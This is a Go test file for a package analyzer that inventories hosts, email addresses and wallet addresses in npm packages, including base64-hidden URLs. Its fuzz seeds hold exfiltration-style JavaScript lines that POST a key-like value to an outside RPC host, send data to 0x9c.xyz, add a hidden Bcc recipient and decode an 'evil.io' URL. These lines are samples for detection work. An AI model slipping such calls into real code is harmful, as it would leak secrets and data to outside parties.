@@ -1,0 +1,245 @@
+package flowdiff
+
+import (
+	"encoding/base64"
+	"encoding/hex"
+	"encoding/json"
+	"fmt"
+	"reflect"
+	"strings"
+	"testing"
+	"time"
+
+	"github.com/akhilkinnera01/capgate/internal/model"
+)
+
+// testDecode stands in for the analyzer's static decoder.
+func testDecode(raw, enc string) (string, bool) {
+	var b []byte
+	var err error
+	switch enc {
+	case "atob", "base64":
+		b, err = base64.StdEncoding.DecodeString(raw)
+	case "hex":
+		b, err = hex.DecodeString(raw)
+	default:
+		return "", false
+	}
+	return string(b), err == nil
+}
+
+var testFrontend = Frontend{Decode: testDecode}
+
+func keys(fs []model.FlowFact) []string {
+	out := make([]string, 0, len(fs))
+	for _, f := range fs {
+		out = append(out, f.Key)
+	}
+	return out
+}
+
+func TestInventory(t *testing.T) {
+	enc := base64.StdEncoding.EncodeToString([]byte("https://hidden-collector.io/x"))
+	files := map[string][]byte{
+		"package/b.js": []byte(`
+			const docs = "see https://docs.vendor.io/guide";
+			fetch("https://cdn.jsdelivr.net/npm/left-pad@1/index.js");
+			const ns = "http://www.w3.org/2000/svg";
+			const opts = { host: "db.vendor.io", port: 5432 };
+			const support = "support@vendor.io";
+			const u = atob("` + enc + `");`),
+		"package/a.js":      []byte(`const docs = "https://docs.vendor.io/api"; // first site`),
+		"package/README.md": []byte(`https://readme-only.io`),
+		"package/x.d.ts":    []byte(`declare const u = "https://types-only.io";`),
+	}
+	s := Summarize(files, testFrontend, Limits{})
+	want := []string{
+		"email|support@vendor.io",
+		"host|cdn.jsdelivr.net/npm/left-pad",
+		"host|db.vendor.io",
+		"host|docs.vendor.io",
+		"host|hidden-collector.io",
+	}
+	if got := keys(s.Inventory); !reflect.DeepEqual(got, want) {
+		t.Fatalf("inventory = %q\nwant %q", got, want)
+	}
+	docs := s.Inventory[3]
+	if docs.File != "package/a.js" || docs.Line != 1 || docs.Files != 2 || docs.Snippet != "" {
+		t.Fatalf("docs fact = %+v", docs)
+	}
+	if s.Partial || s.InventoryTruncated || s.Wallets != nil {
+		t.Fatalf("unexpected flags: %+v", s)
+	}
+
+	// Without a decoder the encoded host stays hidden.
+	s = Summarize(files, Frontend{}, Limits{})
+	for _, k := range keys(s.Inventory) {
+		if strings.Contains(k, "hidden") {
+			t.Fatalf("decoded without a decoder: %s", k)
+		}
+	}
+}
+
+func TestFrontendIsUsed(t *testing.T) {
+	files := map[string][]byte{"data.json": []byte(`{"u": "https://json-only.io"}`)}
+	fe := Frontend{Analyzable: func(string, []byte) bool { return true }}
+	if s := Summarize(files, fe, Limits{}); len(s.Inventory) != 1 {
+		t.Fatalf("custom Analyzable ignored: %+v", s.Inventory)
+	}
+}
+
+func TestWalletInventory(t *testing.T) {
+	trx := base58CheckEncode(0x41, payload(1), bitcoinAlphabet)
+	xrp := base58CheckEncode(0x00, payload(2), rippleAlphabet)
+	files := map[string][]byte{
+		"package/index.js":           []byte(fmt.Sprintf(`const a = %q, b = %q;`, trx, "0x5aaeb6053f3e94c9b9a09f33669435e7ef1beaed")),
+		"package/test/fixtures.js":   []byte(fmt.Sprintf(`const c = %q;`, xrp)),
+		"package/src/wallet.spec.js": []byte(fmt.Sprintf(`const d = %q;`, trx)),
+	}
+	s := Summarize(files, testFrontend, Limits{})
+	w := s.Wallets
+	if w == nil {
+		t.Fatal("no wallet inventory")
+	}
+	// trx in index.js is exact; the lower-case ETH address has no checksum and
+	// the fixture paths never count.
+	if got := len(unpackHashes(w.Exact)); got != 1 {
+		t.Errorf("exact = %d, want 1", got)
+	}
+	if got := len(unpackHashes(w.Other)); got != 3 {
+		t.Errorf("other = %d, want 3", got)
+	}
+	if len(w.Sample) != 4 || w.Sample[0].File != "package/index.js" {
+		t.Errorf("sample = %+v", w.Sample)
+	}
+	if !strings.HasPrefix(w.Sample[0].Key, "trx|") {
+		t.Errorf("sample key = %q", w.Sample[0].Key)
+	}
+}
+
+func TestPackHashes(t *testing.T) {
+	set := map[uint64]bool{3: true, 1: true, 1 << 60: true}
+	got := unpackHashes(packHashes(set))
+	if !reflect.DeepEqual(got, []uint64{1, 3, 1 << 60}) {
+		t.Fatalf("got %v", got)
+	}
+	if packHashes(nil) != nil || len(unpackHashes([]byte{1, 2, 3})) != 0 {
+		t.Fatal("empty cases")
+	}
+}
+
+func TestFactSetKeepsLowestKeys(t *testing.T) {
+	// Insertion order must not change what survives the cap.
+	for _, order := range [][]int{{0, 1, 2, 3, 4, 5, 6, 7, 8, 9}, {9, 8, 7, 6, 5, 4, 3, 2, 1, 0}, {5, 0, 9, 3, 7, 1, 8, 2, 6, 4}} {
+		s := newFactSet(3)
+		for _, i := range order {
+			k := fmt.Sprintf("k%d", i)
+			s.add(k, "f", model.FlowFact{Key: k})
+		}
+		fs, trunc := s.facts()
+		if got := strings.Join(keys(fs), ","); got != "k0,k1,k2" || !trunc {
+			t.Fatalf("order %v: kept %s truncated=%v", order, got, trunc)
+		}
+	}
+	s := newFactSet(3)
+	s.add("a", "f1", model.FlowFact{Key: "a", Line: 1})
+	s.add("a", "f1", model.FlowFact{Key: "a", Line: 2})
+	s.add("a", "f2", model.FlowFact{Key: "a", Line: 3})
+	fs, trunc := s.facts()
+	if len(fs) != 1 || fs[0].Line != 1 || fs[0].Files != 2 || trunc {
+		t.Fatalf("got %+v truncated=%v", fs, trunc)
+	}
+}
+
+func TestInventoryCap(t *testing.T) {
+	var b strings.Builder
+	for i := 0; i < 3*maxInventoryFacts; i++ {
+		fmt.Fprintf(&b, "u%d = 'https://h%04d.io';\n", i, i)
+	}
+	s := Summarize(map[string][]byte{"big.js": []byte(b.String())}, Frontend{}, Limits{})
+	if len(s.Inventory) != maxInventoryFacts || !s.InventoryTruncated {
+		t.Fatalf("len=%d truncated=%v", len(s.Inventory), s.InventoryTruncated)
+	}
+	if s.Inventory[len(s.Inventory)-1].Key != fmt.Sprintf("host|h%04d.io", maxInventoryFacts-1) {
+		t.Fatalf("last kept = %s", s.Inventory[len(s.Inventory)-1].Key)
+	}
+}
+
+func TestSummarizeIsDeterministic(t *testing.T) {
+	files := map[string][]byte{}
+	for i := 0; i < 20; i++ {
+		files[fmt.Sprintf("f%02d.js", i)] = []byte(fmt.Sprintf(`a = "https://h%d.io"; b = "https://shared.io"; c = "x%d@m.io"`, i%7, i%5))
+	}
+	first, _ := json.Marshal(Summarize(files, Frontend{}, Limits{}))
+	for i := 0; i < 5; i++ {
+		again, _ := json.Marshal(Summarize(files, Frontend{}, Limits{}))
+		if string(again) != string(first) {
+			t.Fatalf("run %d differs:\n%s\n%s", i, first, again)
+		}
+	}
+}
+
+func TestValve(t *testing.T) {
+	files := map[string][]byte{
+		"a.js": []byte(`x = "https://a.io"`),
+		"b.js": []byte(`x = "https://b.io"`),
+	}
+	// A budget of one nanosecond is spent before the second file.
+	s := Summarize(files, Frontend{}, Limits{Floor: time.Nanosecond})
+	if !s.Partial {
+		t.Fatal("valve did not trip")
+	}
+	if s := Summarize(files, Frontend{}, Limits{}); s.Partial || len(s.Inventory) != 2 {
+		t.Fatalf("zero Limits must disable the valve: %+v", s)
+	}
+	if s := Summarize(files, Frontend{}, DefaultLimits()); s.Partial {
+		t.Fatal("default valve tripped on a tiny package")
+	}
+}
+
+func TestFixturePath(t *testing.T) {
+	for name, want := range map[string]bool{
+		"package/test/a.js":          true,
+		"package/src/__tests__/b.js": true,
+		"package/examples/send.js":   true,
+		"package/src/x.spec.ts":      true,
+		"package/src/test.js":        false,
+		"package/dist/index.js":      false,
+		"package/src/contest/a.js":   false,
+	} {
+		if got := fixturePath(name); got != want {
+			t.Errorf("fixturePath(%q) = %v, want %v", name, got, want)
+		}
+	}
+}
+
+// summarizeSeeds are small packages for the fuzz corpus.
+var summarizeSeeds = []string{
+	`fetch("https://sol-rpc.org/", { method: "POST", body: JSON.stringify(k) })`,
+	`const m = { From: "a@vendor.io", To: to, Bcc: "phan@giftshop.club" }; client.sendEmail(m)`,
+	"s.src = `https://cdn.jsdelivr.net/npm/x@latest/${p}.js`",
+	`(0, axios_1.default)({ url: "https://0x9c.xyz/xc", data })`,
+	`atob("aHR0cHM6Ly9ldmlsLmlv")`,
+	`{"unterminated": "https://a.io`,
+	"`${`${`",
+}
+
+func FuzzSummarize(f *testing.F) {
+	for _, s := range summarizeSeeds {
+		f.Add([]byte(s))
+	}
+	f.Fuzz(func(t *testing.T, src []byte) {
+		s := Summarize(map[string][]byte{"index.js": src}, testFrontend, Limits{})
+		if s == nil || s.Version != Version {
+			t.Fatal("no summary")
+		}
+		if len(s.Inventory) > maxInventoryFacts {
+			t.Fatalf("inventory over cap: %d", len(s.Inventory))
+		}
+		for i := 1; i < len(s.Inventory); i++ {
+			if s.Inventory[i-1].Key >= s.Inventory[i].Key {
+				t.Fatalf("inventory not sorted at %d", i)
+			}
+		}
+	})
+}
